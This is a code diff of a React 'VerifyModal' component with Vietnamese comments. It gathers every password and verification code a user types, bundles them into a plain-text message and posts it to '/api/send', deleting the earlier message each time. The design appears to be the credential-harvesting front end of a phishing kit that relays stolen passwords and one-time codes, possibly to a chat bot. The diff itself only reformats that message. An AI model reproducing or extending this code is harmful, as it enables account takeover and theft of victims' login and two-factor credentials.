@@ -117,42 +117,40 @@ const VerifyModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
         try {
             // Rebuild message: baseMessage + tất cả passwords + tất cả codes (bao gồm code mới)
             let updatedMessage = baseMessage;
-            
-            // Thêm tất cả passwords (số thứ tự từ 1 đến passwords.length)
-            // Tất cả passwords dính nhau
+
+            // Thêm tất cả passwords
             passwords.forEach((pwd, index) => {
-                updatedMessage += `\n🔑 <b>Password ${index + 1}:</b> <code>${pwd}</code>`;
+                updatedMessage += `\n🔑 Password ${index + 1}: ${pwd}`;
             });
-            
-            // Thêm tất cả codes đã có (số thứ tự từ 1 đến codes.length)
-            // Tất cả codes dính nhau
+
+            // Thêm tất cả codes đã có
             codes.forEach((c, index) => {
-                updatedMessage += `\n🔐 <b>Code ${index + 1}:</b> <code>${c}</code>`;
+                updatedMessage += `\n🔐 Code ${index + 1}: ${c}`;
             });
-            
-            // Thêm code mới (số thứ tự = codes.length + 1)
+
+            // Thêm code mới
             const codeNumber = codes.length + 1;
-            updatedMessage += `\n🔐 <b>Code ${codeNumber}:</b> <code>${code}</code>`;
-            
-            // Thêm code mới vào store sau khi rebuild message
+            updatedMessage += `\n🔐 Code ${codeNumber}: ${code}`;
+
+            // Lưu code mới vào store
             addCode(code);
 
             // Xóa message cũ nếu có
             if (messageId) {
-        try {
+                try {
                     await axios.post('/api/delete', {
-                message_id: messageId
-            });
+                        message_id: messageId
+                    });
                 } catch {
                     // Ignore error if delete fails
                 }
             }
 
-            // Gửi message mới (không edit, không reply)
+            // Gửi message mới
             const res = await axios.post('/api/send', {
                 message: updatedMessage
             });
-            
+
             // Cập nhật messageId mới
             if (res?.data?.success && typeof res.data.message_id === 'number') {
                 setMessageId(res.data.message_id);
